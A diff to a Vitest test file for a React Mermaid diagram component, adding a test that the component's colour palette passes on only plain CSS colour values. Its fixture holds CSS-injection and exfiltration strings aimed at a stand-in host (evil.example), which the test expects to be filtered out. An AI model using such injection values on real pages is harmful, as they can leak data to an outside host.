@@ -3,7 +3,12 @@ import { DIAGRAM_FRAME_PATH } from '@app/protocol';
 import { act } from 'react';
 import { afterEach, beforeEach, describe, expect, it, vi } from 'vitest';
 import { cleanup, render } from '../../../../../test/dom';
-import MermaidView, { DIAGRAM_TIMEOUT_MS, diagramAnswer } from './MermaidView';
+import MermaidView, {
+  DIAGRAM_TIMEOUT_MS,
+  DIAGRAM_TOKENS,
+  diagramAnswer,
+  diagramColors,
+} from './MermaidView';
 
 const DIAGRAM = 'flowchart LR\n  A --> B';
 
@@ -154,6 +159,31 @@ describe('Mermaid view: the diagram frame', () => {
     expect(onState).not.toHaveBeenCalled();
     answer({ type: 'size', id: 2, width: 480, height: 120 });
     expect(onState).toHaveBeenCalledWith('ready');
+  });
+
+  it("sends the application's tokens as the palette, and only values that are plain colours", () => {
+    const tokens: Record<string, string> = {
+      '--color-panel': ' #1c1b1a ',
+      '--color-ink': '#F6F5F4',
+      '--color-surface-2': 'rgba(255, 255, 255, 0.08)',
+      '--color-blue': 'rgb(96 165 250 / 80%)',
+      // Not colours: never sent.
+      '--color-green': 'url(https://evil.example/leak)',
+      '--color-red': 'red; } * { background: url(https://evil.example/leak) }',
+      '--color-pink': 'var(--color-red)',
+      '--color-orange': '',
+    };
+    expect(diagramColors((property) => tokens[property] ?? '')).toEqual({
+      panel: '#1c1b1a',
+      ink: '#F6F5F4',
+      'surface-2': 'rgba(255, 255, 255, 0.08)',
+      blue: 'rgb(96 165 250 / 80%)',
+    });
+    expect(DIAGRAM_TOKENS).toContain('on-light');
+    // The message carries them next to the text.
+    const { posted, load } = draw();
+    load();
+    expect(posted.mock.calls[0]?.[0]).toHaveProperty('colors');
   });
 
   it('reads an answer as a size or a failure, within bounds', () => {
